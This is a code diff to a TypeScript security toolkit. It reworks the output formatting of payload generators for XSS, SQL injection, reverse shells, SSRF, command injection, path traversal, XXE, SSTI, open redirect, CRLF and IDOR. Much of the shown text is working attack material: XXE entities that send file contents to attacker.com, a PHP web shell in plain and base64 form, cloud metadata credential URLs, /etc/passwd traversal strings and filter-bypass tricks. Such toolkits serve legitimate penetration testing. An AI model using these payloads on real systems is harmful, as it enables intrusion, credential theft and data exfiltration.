@@ -8,9 +8,7 @@
 
 import { Tool } from '@/core/types';
 import { S, N, wrapTool } from '@/core/helpers';
-
-const SEPARATOR = '\n---\n';
-
+import { cheatsheetResult, type CheatsheetSection } from '@/core/presentation';
 
 export const securityTools: Tool[] = [
     // =================XSS PAYLOADS=================
@@ -126,22 +124,26 @@ export const securityTools: Tool[] = [
                 `<a href="java\nscript:${payload}">click</a>`,
             ];
 
-            let output = 'XSS Payload Generator\n';
-            const addSection = (title: string, payloads: string[]) => {
-                output += SEPARATOR;
-                output += `${title}\n`;
-                output += SEPARATOR;
-                payloads.forEach((p, i) => {
-                    output += `${i + 1}. ${p}\n`;
-                });
+            const typeLabels: Record<string, string> = {
+                basic: 'Basic Payloads',
+                event: 'Event Handlers',
+                encoded: 'Encoded Variants',
+                bypass: 'Filter Bypass',
+                all: 'All Types',
             };
 
-            if (type === 'basic' || type === 'all') addSection('Basic Payloads', basicPayloads);
-            if (type === 'event' || type === 'all') addSection('Event Handlers', eventPayloads);
-            if (type === 'encoded' || type === 'all') addSection('Encoded Variants', encodedPayloads);
-            if (type === 'bypass' || type === 'all') addSection('Filter Bypass', bypassPayloads);
+            const sections: CheatsheetSection[] = [];
+            if (type === 'basic' || type === 'all') sections.push({ title: 'Basic Payloads', items: basicPayloads });
+            if (type === 'event' || type === 'all') sections.push({ title: 'Event Handlers', items: eventPayloads });
+            if (type === 'encoded' || type === 'all') sections.push({ title: 'Encoded Variants', items: encodedPayloads });
+            if (type === 'bypass' || type === 'all') sections.push({ title: 'Filter Bypass', items: bypassPayloads });
 
-            return output;
+            return cheatsheetResult('XSS Payload Generator', sections, {
+                context: [
+                    { label: 'Payload Type', value: typeLabels[type] ?? type },
+                    { label: 'Injected Code', value: payload },
+                ],
+            });
         }, { label: 'XSS Payloads' }),
     },
 
@@ -270,23 +272,35 @@ export const securityTools: Tool[] = [
             const generic = categoryPayloads['generic'] || [];
             const specific = category !== 'generic' ? (categoryPayloads[dbType] || []) : [];
 
-            let output = 'SQL Injection Cheatsheet\n';
-            output += `Database: ${dbType.toUpperCase()}\n`;
-            output += `Category: ${category}\n`;
+            const dbLabels: Record<string, string> = {
+                generic: 'Generic / Unknown',
+                mysql: 'MySQL',
+                postgres: 'PostgreSQL',
+                mssql: 'MSSQL',
+                oracle: 'Oracle',
+                sqlite: 'SQLite',
+            };
+            const categoryLabels: Record<string, string> = {
+                'auth-bypass': 'Authentication Bypass',
+                union: 'Union-Based',
+                error: 'Error-Based',
+                boolean: 'Boolean Blind',
+                time: 'Time-Based Blind',
+                comments: 'Comment Tricks',
+            };
 
-            output += SEPARATOR;
-            output += 'Generic Payloads\n';
-            output += SEPARATOR;
-            generic.forEach((p, i) => { output += `${i + 1}. ${p}\n`; });
-
+            const dbLabel = dbLabels[dbType] ?? dbType;
+            const sections: CheatsheetSection[] = [{ title: 'Generic Payloads', items: generic }];
             if (specific.length > 0) {
-                output += SEPARATOR;
-                output += `${dbType.toUpperCase()}-Specific\n`;
-                output += SEPARATOR;
-                specific.forEach((p, i) => { output += `${i + 1}. ${p}\n`; });
+                sections.push({ title: `${dbLabel} Specific`, items: specific });
             }
 
-            return output;
+            return cheatsheetResult('SQL Injection Cheatsheet', sections, {
+                context: [
+                    { label: 'Database', value: dbLabel },
+                    { label: 'Category', value: categoryLabels[category] ?? category },
+                ],
+            });
         }, { label: 'SQLi Cheatsheet' }),
     },
 
@@ -402,24 +416,34 @@ export const securityTools: Tool[] = [
                 ],
             };
 
-            let output = 'Reverse Shell Generator\n';
-            output += `Target: ${ip}:${port}\n`;
-            output += `Listener command: nc -lvnp ${port}\n`;
-
-            const addShells = (name: string, list: string[]) => {
-                output += SEPARATOR;
-                output += `${name}\n`;
-                output += SEPARATOR;
-                list.forEach((s, i) => { output += `${i + 1}. ${s}\n\n`; });
+            const shellLabels: Record<string, string> = {
+                bash: 'Bash',
+                python: 'Python',
+                nc: 'Netcat',
+                powershell: 'PowerShell',
+                php: 'PHP',
+                ruby: 'Ruby',
+                perl: 'Perl',
+                java: 'Java',
+                nodejs: 'Node.js',
+                golang: 'Golang',
+                socat: 'Socat',
+                awk: 'Awk',
+                lua: 'Lua',
+                telnet: 'Telnet',
+                openssl: 'OpenSSL',
             };
 
-            if (type === 'all') {
-                Object.entries(shells).forEach(([name, list]) => addShells(name.toUpperCase(), list));
-            } else {
-                addShells(type.toUpperCase(), shells[type] || []);
-            }
+            const sections: CheatsheetSection[] = type === 'all'
+                ? Object.entries(shells).map(([name, list]) => ({ title: shellLabels[name] ?? name, items: list }))
+                : [{ title: shellLabels[type] ?? type, items: shells[type] || [] }];
 
-            return output;
+            return cheatsheetResult('Reverse Shell Generator', sections, {
+                context: [
+                    { label: 'Target', value: `${ip}:${port}` },
+                    { label: 'Listener', value: `nc -lvnp ${port}` },
+                ],
+            });
         }, { label: 'Reverse Shell' }),
     },
 
@@ -469,22 +493,31 @@ export const securityTools: Tool[] = [
                 'http://127.1.1.1',
             ];
 
-            const cloudUrls = [
-                '# AWS',
-                'http://169.254.169.254/latest/meta-data/',
-                'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
-                'http://169.254.169.254/latest/user-data/',
-                'http://169.254.169.254/latest/dynamic/instance-identity/document',
-                '',
-                '# GCP',
-                'http://metadata.google.internal/computeMetadata/v1/',
-                'http://169.254.169.254/computeMetadata/v1/',
-                '',
-                '# Azure',
-                'http://169.254.169.254/metadata/instance?api-version=2021-02-01',
-                '',
-                '# DigitalOcean',
-                'http://169.254.169.254/metadata/v1/',
+            const cloudSections: CheatsheetSection[] = [
+                {
+                    title: 'AWS',
+                    items: [
+                        'http://169.254.169.254/latest/meta-data/',
+                        'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+                        'http://169.254.169.254/latest/user-data/',
+                        'http://169.254.169.254/latest/dynamic/instance-identity/document',
+                    ],
+                },
+                {
+                    title: 'GCP',
+                    items: [
+                        'http://metadata.google.internal/computeMetadata/v1/',
+                        'http://169.254.169.254/computeMetadata/v1/',
+                    ],
+                },
+                {
+                    title: 'Azure',
+                    items: ['http://169.254.169.254/metadata/instance?api-version=2021-02-01'],
+                },
+                {
+                    title: 'DigitalOcean',
+                    items: ['http://169.254.169.254/metadata/v1/'],
+                },
             ];
 
             const internalUrls = [
@@ -506,21 +539,23 @@ export const securityTools: Tool[] = [
                 'ftp://localhost:21',
             ];
 
-            let output = 'SSRF URL Generator\n';
-
-            const addSection = (title: string, urls: string[]) => {
-                output += SEPARATOR;
-                output += `${title}\n`;
-                output += SEPARATOR;
-                urls.forEach(u => { output += `${u}\n`; });
+            const typeLabels: Record<string, string> = {
+                localhost: 'Localhost Bypasses',
+                cloud: 'Cloud Metadata',
+                internal: 'Internal Networks',
+                protocol: 'Protocol Smuggling',
+                all: 'All Types',
             };
 
-            if (type === 'localhost' || type === 'all') addSection('Localhost Bypasses', localhostUrls);
-            if (type === 'cloud' || type === 'all') addSection('Cloud Metadata', cloudUrls);
-            if (type === 'internal' || type === 'all') addSection('Internal Networks', internalUrls);
-            if (type === 'protocol' || type === 'all') addSection('Protocol Smuggling', protocolUrls);
+            const sections: CheatsheetSection[] = [];
+            if (type === 'localhost' || type === 'all') sections.push({ title: 'Localhost Bypasses', items: localhostUrls });
+            if (type === 'cloud' || type === 'all') sections.push(...cloudSections);
+            if (type === 'internal' || type === 'all') sections.push({ title: 'Internal Networks', items: internalUrls });
+            if (type === 'protocol' || type === 'all') sections.push({ title: 'Protocol Smuggling', items: protocolUrls });
 
-            return output;
+            return cheatsheetResult('SSRF URL Generator', sections, {
+                context: [{ label: 'URL Type', value: typeLabels[type] ?? type }],
+            });
         }, { label: 'SSRF URLs' }),
     },
 
@@ -571,14 +606,7 @@ export const securityTools: Tool[] = [
                 '-': ['‐', '‑', '–', '—'],
             };
 
-            let output = 'Unicode Confusables\n';
-            output += `Original: ${text}\n`;
-
-            // Generate a few random variations
-            output += SEPARATOR;
-            output += 'Lookalike Variants\n';
-            output += SEPARATOR;
-
+            const variants: string[] = [];
             for (let v = 0; v < 5; v++) {
                 let variant = '';
                 for (const char of text.toLowerCase()) {
@@ -589,18 +617,23 @@ export const securityTools: Tool[] = [
                         variant += char;
                     }
                 }
-                output += `${v + 1}. ${variant}\n`;
+                variants.push(variant);
             }
 
-            output += '\nCharacter Mappings\n';
+            const mappings: string[] = [];
             for (const char of new Set(text.toLowerCase())) {
                 const lookalikes = confusables[char];
                 if (lookalikes) {
-                    output += `'${char}' → ${lookalikes.slice(0, 5).join(' ')}\n`;
+                    mappings.push(`${char} -> ${lookalikes.slice(0, 5).join(' ')}`);
                 }
             }
 
-            return output;
+            return cheatsheetResult('Unicode Confusables', [
+                { title: 'Lookalike Variants', items: variants },
+                { title: 'Character Mappings', items: mappings },
+            ], {
+                context: [{ label: 'Original', value: text }],
+            });
         }, { label: 'Unicode Confusables' }),
     },
 
@@ -661,30 +694,32 @@ export const securityTools: Tool[] = [
                 `$(${winCmd})`,
             ];
 
-            let output = 'Command Injection Cheatsheet\n';
+            const osLabels: Record<string, string> = {
+                linux: 'Linux/Unix',
+                windows: 'Windows',
+                both: 'Both',
+            };
 
+            const sections: CheatsheetSection[] = [];
             if (os === 'linux' || os === 'both') {
-                output += SEPARATOR;
-                output += `Linux Payloads (command: ${cmd})\n`;
-                output += SEPARATOR;
-                linuxPayloads.forEach((p, i) => { output += `${i + 1}. ${p}\n`; });
+                sections.push({ title: 'Linux Payloads', description: `Command: ${cmd}`, items: linuxPayloads });
             }
-
             if (os === 'windows' || os === 'both') {
-                output += SEPARATOR;
-                output += `Windows Payloads (command: ${winCmd})\n`;
-                output += SEPARATOR;
-                windowsPayloads.forEach((p, i) => { output += `${i + 1}. ${p}\n`; });
+                sections.push({ title: 'Windows Payloads', description: `Command: ${winCmd}`, items: windowsPayloads });
             }
 
-            output += '\n' + '\n';
-            output += 'Common bypass techniques:\n';
-            output += '• Use URL encoding: %26 instead of &\n';
-            output += '• Use whitespace alternatives: ${IFS}, $IFS, {,}\n';
-            output += '• Use quotes: "c"a"t" instead of cat\n';
-            output += '• Use wildcards: /b?n/c?t instead of /bin/cat';
+            const note = [
+                'Common bypass techniques:',
+                '• Use URL encoding: %26 instead of &',
+                '• Use whitespace alternatives: ${IFS}, $IFS, {,}',
+                '• Use quotes: "c"a"t" instead of cat',
+                '• Use wildcards: /b?n/c?t instead of /bin/cat',
+            ].join('\n');
 
-            return output;
+            return cheatsheetResult('Command Injection Cheatsheet', sections, {
+                context: [{ label: 'Target OS', value: osLabels[os] ?? os }],
+                note,
+            });
         }, { label: 'Cmd Injection' }),
     },
 
@@ -742,94 +777,114 @@ export const securityTools: Tool[] = [
                 'xampp/apache/conf/httpd.conf', 'xampp/php/php.ini',
             ];
 
-            let output = 'LFI/Path Traversal Cheatsheet\n';
+            const osLabels: Record<string, string> = {
+                linux: 'Linux/Unix',
+                windows: 'Windows',
+                both: 'Both',
+            };
+            const sections: CheatsheetSection[] = [];
 
             if (os === 'linux' || os === 'both') {
-                output += SEPARATOR;
-                output += 'Linux Target Files\n';
-                output += SEPARATOR;
-                linuxFiles.slice(0, 10).forEach(f => { output += `${dots}${f}\n`; });
-                output += '... and more system files\n';
-
-                output += SEPARATOR;
-                output += 'URL Encoding\n';
-                output += SEPARATOR;
-                output += `${dots.replace(/\.\./g, '%2e%2e').replace(/\//g, '%2f')}etc/passwd\n`;
-                output += `%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd\n`;
-                output += `..%2f..%2f..%2fetc%2fpasswd\n`;
-                output += `%2e%2e/%2e%2e/%2e%2e/etc/passwd\n`;
-
-                output += SEPARATOR;
-                output += 'Double URL Encoding\n';
-                output += SEPARATOR;
-                output += `..%252f..%252f..%252fetc/passwd\n`;
-                output += `%252e%252e%252f%252e%252e%252fetc%252fpasswd\n`;
-                output += `..%255c..%255c..%255cetc/passwd (backslash)\n`;
-
-                output += SEPARATOR;
-                output += 'Null Byte Injection\n';
-                output += SEPARATOR;
-                output += `../../../etc/passwd%00\n`;
-                output += `../../../etc/passwd%00.jpg\n`;
-                output += `../../../etc/passwd%00.php\n`;
-                output += `..%00/..%00/..%00/etc/passwd\n`;
-
-                output += SEPARATOR;
-                output += 'Unicode/UTF-8 Encoding\n';
-                output += SEPARATOR;
-                output += `..%c0%af..%c0%afetc/passwd (overlong /)\n`;
-                output += `..%c1%9c..%c1%9cetc/passwd (overlong \\)\n`;
-                output += `..%c0%2f..%c0%2fetc/passwd\n`;
-                output += `%uff0e%uff0e%u2215etc/passwd (fullwidth)\n`;
-                output += `..%u2216..%u2216etc/passwd\n`;
-
-                output += SEPARATOR;
-                output += 'Path Truncation\n';
-                output += SEPARATOR;
-                output += `../../../etc/passwd....................[256+ chars]\n`;
-                output += `../../../etc/passwd/./././././.[repeat]\n`;
-
-                output += SEPARATOR;
-                output += 'Filter Bypass\n';
-                output += SEPARATOR;
-                output += `....//....//....//etc/passwd\n`;
-                output += `..../..../..../etc/passwd\n`;
-                output += `....\\\\....\\\\....\\\\etc/passwd\n`;
-                output += `..///////../////..////etc/passwd\n`;
-                output += `..\\..\\.\\..\\..\\etc\\passwd\n`;
-
-                output += SEPARATOR;
-                output += 'PHP Wrappers\n';
-                output += SEPARATOR;
-                output += `php://filter/convert.base64-encode/resource=/etc/passwd\n`;
-                output += `php://filter/read=string.rot13/resource=/etc/passwd\n`;
-                output += `php://filter/convert.iconv.utf-8.utf-16/resource=/etc/passwd\n`;
-                output += `php://filter/zlib.deflate/convert.base64-encode/resource=/etc/passwd\n`;
-                output += `php://input (POST: <?php system($_GET['c']); ?>)\n`;
-                output += `data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+\n`;
-                output += `expect://id\n`;
-                output += `phar://./archive.phar/file.txt\n`;
-                output += `zip://archive.zip#file.txt\n\n`;
+                sections.push(
+                    {
+                        title: 'Linux Target Files',
+                        description: `Traversal depth: ${depth}`,
+                        items: linuxFiles.slice(0, 10).map(f => `${dots}${f}`),
+                    },
+                    {
+                        title: 'URL Encoding',
+                        items: [
+                            `${dots.replace(/\.\./g, '%2e%2e').replace(/\//g, '%2f')}etc/passwd`,
+                            `%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd`,
+                            `..%2f..%2f..%2fetc%2fpasswd`,
+                            `%2e%2e/%2e%2e/%2e%2e/etc/passwd`,
+                        ],
+                    },
+                    {
+                        title: 'Double URL Encoding',
+                        items: [
+                            `..%252f..%252f..%252fetc/passwd`,
+                            `%252e%252e%252f%252e%252e%252fetc%252fpasswd`,
+                            `..%255c..%255c..%255cetc/passwd (backslash)`,
+                        ],
+                    },
+                    {
+                        title: 'Null Byte Injection',
+                        items: [
+                            `../../../etc/passwd%00`,
+                            `../../../etc/passwd%00.jpg`,
+                            `../../../etc/passwd%00.php`,
+                            `..%00/..%00/..%00/etc/passwd`,
+                        ],
+                    },
+                    {
+                        title: 'Unicode/UTF-8 Encoding',
+                        items: [
+                            `..%c0%af..%c0%afetc/passwd (overlong /)`,
+                            `..%c1%9c..%c1%9cetc/passwd (overlong \\)`,
+                            `..%c0%2f..%c0%2fetc/passwd`,
+                            `%uff0e%uff0e%u2215etc/passwd (fullwidth)`,
+                            `..%u2216..%u2216etc/passwd`,
+                        ],
+                    },
+                    {
+                        title: 'Path Truncation',
+                        items: [
+                            `../../../etc/passwd....................[256+ chars]`,
+                            `../../../etc/passwd/./././././.[repeat]`,
+                        ],
+                    },
+                    {
+                        title: 'Filter Bypass',
+                        items: [
+                            `....//....//....//etc/passwd`,
+                            `..../..../..../etc/passwd`,
+                            `....\\\\....\\\\....\\\\etc/passwd`,
+                            `..///////../////..////etc/passwd`,
+                            `..\\..\\.\\..\\..\\etc\\passwd`,
+                        ],
+                    },
+                    {
+                        title: 'PHP Wrappers',
+                        items: [
+                            `php://filter/convert.base64-encode/resource=/etc/passwd`,
+                            `php://filter/read=string.rot13/resource=/etc/passwd`,
+                            `php://filter/convert.iconv.utf-8.utf-16/resource=/etc/passwd`,
+                            `php://filter/zlib.deflate/convert.base64-encode/resource=/etc/passwd`,
+                            `php://input (POST: <?php system($_GET['c']); ?>)`,
+                            `data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+`,
+                            `expect://id`,
+                            `phar://./archive.phar/file.txt`,
+                            `zip://archive.zip#file.txt`,
+                        ],
+                    },
+                );
             }
 
             if (os === 'windows' || os === 'both') {
-                output += SEPARATOR;
-                output += 'Windows Target Files\n';
-                output += SEPARATOR;
-                windowsFiles.slice(0, 6).forEach(f => { output += `${winDots}${f}\n`; });
-
-                output += SEPARATOR;
-                output += 'Windows Encodings\n';
-                output += SEPARATOR;
-                output += `..\\..\\..\\windows\\win.ini\n`;
-                output += `..%5c..%5c..%5cwindows%5cwin.ini\n`;
-                output += `..%255c..%255c..%255cwindows%255cwin.ini\n`;
-                output += `....\\\\....\\\\windows\\win.ini\n`;
-                output += `file:///c:/windows/win.ini\n`;
-                output += `\\\\?\\c:\\windows\\win.ini (UNC)\n\n`;
+                sections.push(
+                    {
+                        title: 'Windows Target Files',
+                        description: `Traversal depth: ${depth}`,
+                        items: windowsFiles.slice(0, 6).map(f => `${winDots}${f}`),
+                    },
+                    {
+                        title: 'Windows Encodings',
+                        items: [
+                            `..\\..\\..\\windows\\win.ini`,
+                            `..%5c..%5c..%5cwindows%5cwin.ini`,
+                            `..%255c..%255c..%255cwindows%255cwin.ini`,
+                            `....\\\\....\\\\windows\\win.ini`,
+                            `file:///c:/windows/win.ini`,
+                            `\\\\?\\c:\\windows\\win.ini (UNC)`,
+                        ],
+                    },
+                );
             }
 
-            return output;
+            return cheatsheetResult('LFI/Path Traversal Cheatsheet', sections, {
+                context: [{ label: 'Target OS', value: osLabels[os] ?? os }],
+            });
         }, { label: 'LFI Payloads' }),
     },
 
@@ -852,61 +907,76 @@ export const securityTools: Tool[] = [
             const file = S(inputs.file) || '/etc/passwd';
             const oob = S(inputs.oobUrl);
 
-            let output = 'XXE Payload Generator\n';
-
-            output += SEPARATOR;
-            output += 'Classic XXE (File Read)\n';
-            output += SEPARATOR;
-            output += `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://${file}">]>\n<foo>&xxe;</foo>\n\n`;
-            output += `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ELEMENT foo ANY>\n<!ENTITY xxe SYSTEM "file://${file}">]>\n<foo>&xxe;</foo>\n\n`;
-
-            output += SEPARATOR;
-            output += 'PHP Wrappers\n';
-            output += SEPARATOR;
-            output += `<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode/resource=${file}">\n`;
-            output += `<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=${file}">\n`;
-            output += `<!ENTITY xxe SYSTEM "expect://id">\n\n`;
-
-            output += SEPARATOR;
-            output += 'SSRF via XXE\n';
-            output += SEPARATOR;
-            output += `<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">\n`;
-            output += `<!ENTITY xxe SYSTEM "http://localhost:8080/admin">\n`;
-            output += `<!ENTITY xxe SYSTEM "gopher://localhost:6379/_INFO">\n\n`;
-
-            output += SEPARATOR;
-            output += 'Blind XXE (Parameter Entities)\n';
-            output += SEPARATOR;
-            output += `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd">%xxe;]>\n`;
-            output += `<!DOCTYPE foo [<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?x=%file;'>">\n%eval;%exfil;]>\n\n`;
+            const sections: CheatsheetSection[] = [
+                {
+                    title: 'Classic XXE (File Read)',
+                    items: [
+                        `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://${file}">]>\n<foo>&xxe;</foo>`,
+                        `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ELEMENT foo ANY>\n<!ENTITY xxe SYSTEM "file://${file}">]>\n<foo>&xxe;</foo>`,
+                    ],
+                },
+                {
+                    title: 'PHP Wrappers',
+                    items: [
+                        `<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode/resource=${file}">`,
+                        `<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=${file}">`,
+                        `<!ENTITY xxe SYSTEM "expect://id">`,
+                    ],
+                },
+                {
+                    title: 'SSRF via XXE',
+                    items: [
+                        `<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">`,
+                        `<!ENTITY xxe SYSTEM "http://localhost:8080/admin">`,
+                        `<!ENTITY xxe SYSTEM "gopher://localhost:6379/_INFO">`,
+                    ],
+                },
+                {
+                    title: 'Blind XXE (Parameter Entities)',
+                    items: [
+                        `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd">%xxe;]>`,
+                        `<!DOCTYPE foo [<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?x=%file;'>">\n%eval;%exfil;]>`,
+                    ],
+                },
+            ];
 
             if (oob) {
-                output += SEPARATOR;
-                output += 'OOB Data Exfiltration\n';
-                output += SEPARATOR;
-                output += `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "${oob}/xxe.dtd">%xxe;]>\n\n`;
-                output += '# Save as xxe.dtd on your server:\n';
-                output += `<!ENTITY % file SYSTEM "file://${file}">\n`;
-                output += `<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM '${oob}/?data=%file;'>">\n`;
-                output += '%eval;\n%exfiltrate;\n\n';
+                sections.push({
+                    title: 'OOB Data Exfiltration',
+                    items: [
+                        `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "${oob}/xxe.dtd">%xxe;]>`,
+                        `# Save as xxe.dtd on your server:\n<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM '${oob}/?data=%file;'>">\n%eval;\n%exfiltrate;`,
+                    ],
+                });
             }
 
-            output += SEPARATOR;
-            output += 'Error-Based XXE\n';
-            output += SEPARATOR;
-            output += `<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">\n%eval;%error;\n\n`;
+            sections.push(
+                {
+                    title: 'Error-Based XXE',
+                    items: [
+                        `<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">\n%eval;%error;`,
+                    ],
+                },
+                {
+                    title: 'XInclude Attack',
+                    items: [
+                        `<foo xmlns:xi="http://www.w3.org/2001/XInclude">\n<xi:include parse="text" href="file://${file}"/></foo>`,
+                    ],
+                },
+                {
+                    title: 'SVG XXE',
+                    items: [
+                        `<?xml version="1.0"?>\n<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file://${file}">]>\n<svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>`,
+                    ],
+                },
+            );
 
-            output += SEPARATOR;
-            output += 'XInclude Attack\n';
-            output += SEPARATOR;
-            output += `<foo xmlns:xi="http://www.w3.org/2001/XInclude">\n<xi:include parse="text" href="file://${file}"/></foo>\n\n`;
-
-            output += SEPARATOR;
-            output += 'SVG XXE\n';
-            output += SEPARATOR;
-            output += `<?xml version="1.0"?>\n<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file://${file}">]>\n<svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>\n`;
-
-            return output;
+            return cheatsheetResult('XXE Payload Generator', sections, {
+                context: [
+                    { label: 'Target File', value: file },
+                    ...(oob ? [{ label: 'OOB Server', value: oob }] : []),
+                ],
+            });
         }, { label: 'XXE Payloads' }),
     },
 
@@ -1030,24 +1100,26 @@ export const securityTools: Tool[] = [
                 ],
             };
 
-            let output = 'SSTI Payload Generator\n';
-            output += 'Detection: {{7*7}} or ${7*7} → should return 49\n';
-
-            const addEngine = (name: string, list: string[]) => {
-                output += SEPARATOR;
-                output += `${name}\n`;
-                output += SEPARATOR;
-                list.forEach((p, i) => { output += `${i + 1}. ${p}\n`; });
-                output += '\n';
+            const engineLabels: Record<string, string> = {
+                jinja2: 'Jinja2 (Python)',
+                twig: 'Twig (PHP)',
+                freemarker: 'Freemarker (Java)',
+                velocity: 'Velocity (Java)',
+                smarty: 'Smarty (PHP)',
+                mako: 'Mako (Python)',
+                erb: 'ERB (Ruby)',
+                pebble: 'Pebble (Java)',
+                jade: 'Jade/Pug (Node)',
             };
 
-            if (engine === 'all') {
-                Object.entries(payloads).forEach(([name, list]) => addEngine(name.toUpperCase(), list));
-            } else {
-                addEngine(engine.toUpperCase(), payloads[engine] || []);
-            }
+            const sections: CheatsheetSection[] = engine === 'all'
+                ? Object.entries(payloads).map(([name, list]) => ({ title: engineLabels[name] ?? name, items: list }))
+                : [{ title: engineLabels[engine] ?? engine, items: payloads[engine] || [] }];
 
-            return output;
+            return cheatsheetResult('SSTI Payload Generator', sections, {
+                context: [{ label: 'Template Engine', value: engine === 'all' ? 'All Engines' : (engineLabels[engine] ?? engine) }],
+                note: 'Detection: {{7*7}} or ${7*7} should return 49.',
+            });
         }, { label: 'SSTI Payloads' }),
     },
 
@@ -1069,24 +1141,24 @@ export const securityTools: Tool[] = [
         execute: async (inputs) => wrapTool(() => {
             const target = S(inputs.target) || 'https://evil.com';
 
-            let output = 'Open Redirect Cheatsheet\n';
+            const payloads = [
+                `//evil.com`,
+                `\\/\\/evil.com`,
+                `/\\evil.com`,
+                `//evil.com/%2f..`,
+                `https:evil.com`,
+                `http://legit.com@evil.com`,
+                `http://evil.com#legit.com`,
+                `http://evil.com?legit.com`,
+                target.replace('https://', '%68%74%74%70%73%3a%2f%2f'),
+            ];
 
-            output += SEPARATOR;
-            output += 'Bypass Payloads\n';
-            output += SEPARATOR;
-            output += `//evil.com\n`;
-            output += `\\/\\/evil.com\n`;
-            output += `/\\evil.com\n`;
-            output += `//evil.com/%2f..\n`;
-            output += `https:evil.com\n`;
-            output += `http://legit.com@evil.com\n`;
-            output += `http://evil.com#legit.com\n`;
-            output += `http://evil.com?legit.com\n`;
-            output += `${target.replace('https://', '%68%74%74%70%73%3a%2f%2f')}\n\n`;
-
-            output += 'Test with: ?url=, ?redirect=, ?next=, ?return=\n';
-
-            return output;
+            return cheatsheetResult('Open Redirect Cheatsheet', [
+                { title: 'Bypass Payloads', items: payloads },
+            ], {
+                context: [{ label: 'Redirect Target', value: target }],
+                note: 'Test with: ?url=, ?redirect=, ?next=, ?return=',
+            });
         }, { label: 'Open Redirect' }),
     },
 
@@ -1174,32 +1246,34 @@ export const securityTools: Tool[] = [
                 }
             };
 
-            let output = 'CRLF Injection Cheatsheet\n';
-
-            const addSection = (key: string) => {
-                const section = sections[key as keyof typeof sections];
-                if (section) {
-                    output += SEPARATOR;
-                    output += `${section.title}\n`;
-                    output += SEPARATOR;
-                    section.items.forEach(item => { output += `${item}\n`; });
-                    output += '\n';
-                }
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                basic: 'Basic Payloads',
+                headers: 'Header Injection',
+                splitting: 'Response Splitting',
+                encoded: 'Encoded Variations',
+                smuggling: 'Request Smuggling',
             };
 
-            if (category === 'all') {
-                Object.keys(sections).forEach(key => addSection(key));
-            } else {
-                addSection(category);
-            }
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : (() => {
+                    const section = sections[category as keyof typeof sections];
+                    return section ? [section] : [];
+                })();
 
-            output += 'Test Parameters\n';
-            output += '• ?url=, ?redirect=, ?next=, ?return=\n';
-            output += '• Host header, X-Forwarded-For, Referer\n';
-            output += '• User-Agent, Cookie values\n';
-            output += '• Any header that gets reflected\n';
+            const note = [
+                'Test Parameters',
+                '• ?url=, ?redirect=, ?next=, ?return=',
+                '• Host header, X-Forwarded-For, Referer',
+                '• User-Agent, Cookie values',
+                '• Any header that gets reflected',
+            ].join('\n');
 
-            return output;
+            return cheatsheetResult('CRLF Injection Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+                note,
+            });
         }, { label: 'CRLF Injection' }),
     },
 
@@ -1325,26 +1399,28 @@ export const securityTools: Tool[] = [
                 }
             };
 
-            let output = 'IDOR/Broken Access Control Cheatsheet\n';
-
-            const addSection = (key: string) => {
-                const section = sections[key as keyof typeof sections];
-                if (section) {
-                    output += SEPARATOR;
-                    output += `${section.title}\n`;
-                    output += SEPARATOR;
-                    section.items.forEach(item => { output += `${item}\n`; });
-                    output += '\n';
-                }
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                numeric: 'Numeric ID Manipulation',
+                encoded: 'Encoded/Hashed IDs',
+                pollution: 'Parameter Pollution',
+                http: 'HTTP Method Tampering',
+                path: 'Path Traversal IDs',
+                headers: 'Header Bypasses',
+                graphql: 'GraphQL IDOR',
+                params: 'Vulnerable Parameters',
             };
 
-            if (category === 'all') {
-                Object.keys(sections).forEach(key => addSection(key));
-            } else {
-                addSection(category);
-            }
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : (() => {
+                    const section = sections[category as keyof typeof sections];
+                    return section ? [section] : [];
+                })();
 
-            return output;
+            return cheatsheetResult('IDOR/Broken Access Control Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
         }, { label: 'IDOR Cheatsheet' }),
     },
 ];
